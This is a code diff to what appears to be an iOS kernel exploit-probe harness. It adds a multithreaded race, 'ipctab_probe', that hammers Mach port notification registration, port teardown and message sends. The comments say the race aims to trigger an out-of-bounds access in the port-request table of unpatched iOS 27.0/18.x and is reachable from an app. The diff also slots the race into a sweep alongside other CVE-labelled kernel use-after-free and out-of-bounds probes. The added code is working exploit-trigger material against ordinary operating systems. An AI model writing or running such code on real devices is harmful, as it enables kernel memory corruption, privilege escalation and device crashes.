@@ -3086,6 +3086,143 @@ static void hidfp_uaf_probe(void)
     log_line("[i] hidfp: done\n");
 }
 
+// ===== ipc port-request table race (duper-cves 09_kernel_uaf §1) =====
+// iOS 27.2 added bounds+NULL traps to every index-consumer of the per-space
+// port-request table (ipc_port.c: dead-name/send-possible notification
+// records, 16-byte stride). 27.0/18.x has unchecked idx*16 loads and
+// conditional OOB writes through a stale saved index. App-reachable via
+// mach_port_request_notification + port teardown + mach_msg send race.
+// May panic.
+#define IPCTAB_NPORTS 192
+static volatile int ipctab_stop;
+static volatile unsigned long ipctab_regs, ipctab_dallocs, ipctab_sends;
+
+typedef struct {
+    mach_port_t ports[IPCTAB_NPORTS];
+    mach_port_t notify;
+} ipctab_ctx_t;
+
+static void *ipctab_reg(void *arg)
+{
+    ipctab_ctx_t *cx = (ipctab_ctx_t *)arg;
+    mach_msg_type_name_t prev = 0;
+    while (!ipctab_stop) {
+        for (int i = 0; i < IPCTAB_NPORTS; i++) {
+            kern_return_t kr = mach_port_request_notification(
+                cx->ports[i], MACH_NOTIFY_DEAD_NAME, 0, cx->notify,
+                MACH_MSG_TYPE_MAKE_SEND_ONCE, &prev);
+            if (kr == KERN_SUCCESS) ipctab_regs++;
+            kr = mach_port_request_notification(
+                cx->ports[i], MACH_NOTIFY_SEND_POSSIBLE, 0, cx->notify,
+                MACH_MSG_TYPE_MAKE_SEND_ONCE, &prev);
+            if (kr == KERN_SUCCESS) ipctab_regs++;
+        }
+        sched_yield();
+    }
+    return NULL;
+}
+
+static void *ipctab_teardown(void *arg)
+{
+    ipctab_ctx_t *cx = (ipctab_ctx_t *)arg;
+    while (!ipctab_stop) {
+        for (int i = 0; i < IPCTAB_NPORTS; i++) {
+            // drop send rights + destroy name -> request-table entry teardown
+            mach_port_mod_refs(mach_task_self(), cx->ports[i],
+                               MACH_PORT_RIGHT_SEND, -8);
+            mach_port_deallocate(mach_task_self(), cx->ports[i]);
+            mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE,
+                               &cx->ports[i]);
+            mach_port_insert_right(mach_task_self(), cx->ports[i],
+                cx->ports[i], MACH_MSG_TYPE_MAKE_SEND);
+            ipctab_dallocs++;
+        }
+        sched_yield();
+    }
+    return NULL;
+}
+
+static void *ipctab_send(void *arg)
+{
+    ipctab_ctx_t *cx = (ipctab_ctx_t *)arg;
+    struct {
+        mach_msg_header_t hdr;
+        char body[64];
+    } msg;
+    memset(&msg, 0, sizeof(msg));
+    msg.hdr.msgh_size = sizeof(msg);
+    msg.hdr.msgh_remote_port = cx->ports[0];
+    msg.hdr.msgh_local_port = MACH_PORT_NULL;
+    msg.hdr.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND,
+                                       MACH_MSG_TYPE_MAKE_SEND_ONCE);
+    msg.hdr.msgh_id = 0x1337;
+    while (!ipctab_stop) {
+        for (int i = 0; i < IPCTAB_NPORTS; i++) {
+            msg.hdr.msgh_remote_port = cx->ports[i];
+            kern_return_t kr = mach_msg(&msg.hdr, MACH_SEND_MSG,
+                                        sizeof(msg), 0, MACH_PORT_NULL,
+                                        MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+            (void)kr;
+            ipctab_sends++;
+        }
+    }
+    return NULL;
+}
+
+static void ipctab_probe(void)
+{
+    log_line("[i] ipctab: port-request table OOB race start\n");
+    ipctab_ctx_t *cx = calloc(1, sizeof(ipctab_ctx_t));
+    if (!cx) return;
+    for (int i = 0; i < IPCTAB_NPORTS; i++) {
+        if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE,
+                               &cx->ports[i]) != KERN_SUCCESS) {
+            sum_line("ipctab: port alloc fail at %d", i);
+            free(cx);
+            return;
+        }
+        mach_port_insert_right(mach_task_self(), cx->ports[i],
+            cx->ports[i], MACH_MSG_TYPE_MAKE_SEND);
+    }
+    if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE,
+                           &cx->notify) != KERN_SUCCESS) {
+        sum_line("ipctab: notify alloc fail");
+        free(cx);
+        return;
+    }
+    mach_port_insert_right(mach_task_self(), cx->notify,
+        cx->notify, MACH_MSG_TYPE_MAKE_SEND);
+
+    ipctab_stop = 0;
+    ipctab_regs = ipctab_dallocs = ipctab_sends = 0;
+    pthread_t t1, t2, t3;
+    pthread_create(&t1, NULL, ipctab_reg, cx);
+    pthread_create(&t2, NULL, ipctab_teardown, cx);
+    pthread_create(&t3, NULL, ipctab_send, cx);
+    for (int t = 0; t < 6 && !ipctab_stop; t++) {
+        sleep(5);
+        sum_line("ipctab: t=%ds regs=%lu dallocs=%lu sends=%lu",
+                 (t + 1) * 5, ipctab_regs, ipctab_dallocs, ipctab_sends);
+    }
+    ipctab_stop = 1;
+    pthread_join(t1, NULL); pthread_join(t2, NULL); pthread_join(t3, NULL);
+
+    for (int i = 0; i < IPCTAB_NPORTS; i++) {
+        mach_port_mod_refs(mach_task_self(), cx->ports[i],
+                           MACH_PORT_RIGHT_RECEIVE, -1);
+        mach_port_mod_refs(mach_task_self(), cx->ports[i],
+                           MACH_PORT_RIGHT_SEND, -1);
+    }
+    mach_port_mod_refs(mach_task_self(), cx->notify,
+                       MACH_PORT_RIGHT_RECEIVE, -1);
+    mach_port_mod_refs(mach_task_self(), cx->notify,
+                       MACH_PORT_RIGHT_SEND, -1);
+    free(cx);
+    sum_line("ipctab: done regs=%lu dallocs=%lu sends=%lu",
+             ipctab_regs, ipctab_dallocs, ipctab_sends);
+    log_line("[i] ipctab: done\n");
+}
+
 // ===== CVE-2026-28819: Skywalk/AppleBCM packet_copy OOB write =====
 // Recon + selector sweep on IOSkywalkInterface / AppleBCMWLAN user clients.
 // The real trigger needs a crafted mbuf/pkt; first find what selectors
@@ -5225,6 +5362,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(skywalk_probe);     // 28819 IOSkywalk/BCM user-client recon+selmap - may panic
         SWEEP_PHASE(iohid_leak_probe);  // 28943 IOHID getProperty KVA leak (no panic)
         SWEEP_PHASE(hidfp_uaf_probe);   // 28992 FastPath sel2/sel1 lifecycle race - may panic
+        SWEEP_PHASE(ipctab_probe);      // ipc port-request table OOB race (27.2 fix wave) - may panic
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ave2_64747_probe);  // 64747 macOS->iOS wire-format create/configure probe
